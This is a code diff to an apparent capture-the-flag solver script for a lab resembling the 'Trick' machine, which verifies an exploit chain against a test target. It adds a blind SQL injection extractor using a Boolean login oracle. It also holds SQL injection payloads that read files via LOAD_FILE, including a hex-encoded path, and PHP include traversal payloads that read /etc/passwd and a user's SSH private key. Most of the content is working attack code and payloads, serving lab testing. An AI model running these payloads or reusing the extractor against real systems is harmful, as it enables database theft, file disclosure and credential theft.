@@ -11,6 +11,8 @@ from urllib.request import Request, urlopen
 
 TARGET = os.environ.get("TARGET", "trick-target")
 BASE = "http://" + TARGET
+DATABASE_FLAG = os.environ["EXPECTED_DATABASE_FLAG"]
+FILE_FLAG = os.environ["EXPECTED_FILE_FLAG"]
 USER_FLAG = os.environ["EXPECTED_USER_FLAG"]
 ROOT_FLAG = os.environ["EXPECTED_ROOT_FLAG"]
 KEY_PATH = "/tmp/trick-michael-id_rsa"
@@ -37,10 +39,31 @@ def http(host, path="/", data=None):
 
 def login_probe(username):
     return http(
-        "preprod-payroll.trick.htb",
+        "preprod-payroll.trick.test",
         "/ajax.php?action=login",
         {"username": username, "password": "not-the-password"},
     ).strip()
+
+def extract_blind(expression, expected):
+    """Recover a 22-character TTP Flag through the real login Boolean oracle."""
+    recovered = []
+    for position in range(1, len(expected) + 1):
+        low, high = 32, 126
+        while low < high:
+            middle = (low + high) // 2
+            predicate = (
+                "ASCII(SUBSTRING((" + expression + ")," +
+                str(position) + ",1))>" + str(middle)
+            )
+            payload = "' OR IF(" + predicate + ",1,0)=1 -- -"
+            if login_probe(payload) == "1":
+                low = middle + 1
+            else:
+                high = middle
+        recovered.append(chr(low))
+    value = "".join(recovered)
+    assert value == expected, f"blind SQL extraction mismatch: {value!r}"
+    return value
 
 def ssh(command, *, timeout=15, check=True):
     return run(
@@ -62,16 +85,16 @@ def main():
     print("== DNS reconnaissance ==")
     target_ip = socket.gethostbyname(TARGET)
     reverse = run(["dig", "-x", target_ip, "@" + TARGET, "+short"]).stdout.strip()
-    assert reverse == "trick.htb.", f"unexpected PTR: {reverse!r}"
-    axfr = run(["dig", "axfr", "trick.htb", "@" + TARGET]).stdout
-    assert "preprod-payroll.trick.htb." in axfr
-    assert "preprod-marketing.trick.htb." not in axfr
+    assert reverse == "trick.test.", f"unexpected PTR: {reverse!r}"
+    axfr = run(["dig", "axfr", "trick.test", "@" + TARGET]).stdout
+    assert "preprod-payroll.trick.test." in axfr
+    assert "preprod-marketing.trick.test." not in axfr
     print("PASS: real PTR response and transferable authoritative zone")
 
     print("== Virtual-host discovery ==")
-    landing = http("trick.htb", "/")
-    payroll = http("preprod-payroll.trick.htb", "/")
-    marketing = http("preprod-marketing.trick.htb", "/")
+    landing = http("trick.test", "/")
+    payroll = http("preprod-payroll.trick.test", "/")
+    marketing = http("preprod-marketing.trick.test", "/")
     assert "Coming Soon" in landing
     assert "Payroll Management System" in payroll
     assert "Technology that moves your business forward" in marketing
@@ -80,28 +103,47 @@ def main():
     print("== Real SQL injection and database FILE boundary ==")
     assert login_probe("not-a-real-user") == "3"
     assert login_probe("' OR 1=1 -- -") == "1"
-    marker = "' OR IF(LOCATE('preprod-marketing.trick.htb',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
+    marker = "' OR IF(LOCATE('preprod-marketing.trick.test',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(marker) == "1", "MariaDB FILE read did not expose the actual Nginx vhost config"
     negative = "' OR IF(LOCATE('not-a-vhost.invalid',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(negative) == "3", "boolean false condition did not change the response"
     denied_key = "' OR IF(LOAD_FILE('/home/michael/.ssh/id_rsa') IS NULL,1,0)=1 -- -"
     assert login_probe(denied_key) == "1", "MariaDB should not be able to read Michael's mode-0600 private key"
-    print("PASS: login SQLi, boolean file-content inference and OS permission boundary")
+    assert login_probe("' OR IF(1=1,1,0)=1 -- -") == "1", "Boolean IF oracle is not behaving as expected"
+    assert login_probe("' OR IF((SELECT COUNT(*) FROM challenge_flags)>0,1,0)=1 -- -") == "1", "SQLi cannot read the Challenge Flag table"
+    assert login_probe("' OR IF(ASCII(SUBSTRING((SELECT flag_value FROM challenge_flags WHERE flag_name='payroll'),1,1))=84,1,0)=1 -- -") == "1", "SQLi cannot read the first character of the database Flag"
+    database_flag = extract_blind(
+        "SELECT flag_value FROM challenge_flags WHERE flag_name='payroll'",
+        DATABASE_FLAG,
+    )
+    assert database_flag == DATABASE_FLAG
+    print("PASS: database Flag recovered")
+    file_path_sql = "0x2f6574632f6e67696e782f61756469742f706179726f6c6c2d61756469742e747874"
+    file_probe = "' OR IF(LENGTH(LOAD_FILE(" + file_path_sql + "))>0,1,0)=1 -- -"
+    assert login_probe(file_probe) == "1", "MariaDB cannot read the baked File Disclosure Flag"
+    file_flag = extract_blind(
+        "TRIM(LOAD_FILE(" + file_path_sql + "))",
+        FILE_FLAG,
+    )
+    assert file_flag == FILE_FLAG
+    print("PASS: SQLi Boolean oracle extracted the real MariaDB Challenge Flag")
+    print("PASS: LOAD_FILE extracted a separate Flag from a mysql-readable file")
+    print("PASS: login SQLi, file-content inference and OS permission boundary")
 
     print("== Genuine PHP include traversal ==")
     passwd = http(
-        "preprod-marketing.trick.htb",
+        "preprod-marketing.trick.test",
         "/index.php?" + urlencode({"page": "....//....//....//etc/passwd"}),
     )
     assert re.search(r"^michael:x:1001:", passwd, re.M), "nested traversal did not read the real /etc/passwd"
     status = http(
-        "preprod-marketing.trick.htb",
+        "preprod-marketing.trick.test",
         "/index.php?" + urlencode({"page": "....//....//....//proc/self/status"}),
     )
     uid = re.search(r"^Uid:\s+(\d+)", status, re.M)
     assert uid and uid.group(1) == "1001", f"marketing PHP-FPM is not running as michael: {uid.group(0) if uid else 'Uid missing'}"
     private_key = http(
-        "preprod-marketing.trick.htb",
+        "preprod-marketing.trick.test",
         "/index.php?" + urlencode({"page": "....//....//....//home/michael/.ssh/id_rsa"}),
     )
     assert "BEGIN OPENSSH PRIVATE KEY" in private_key
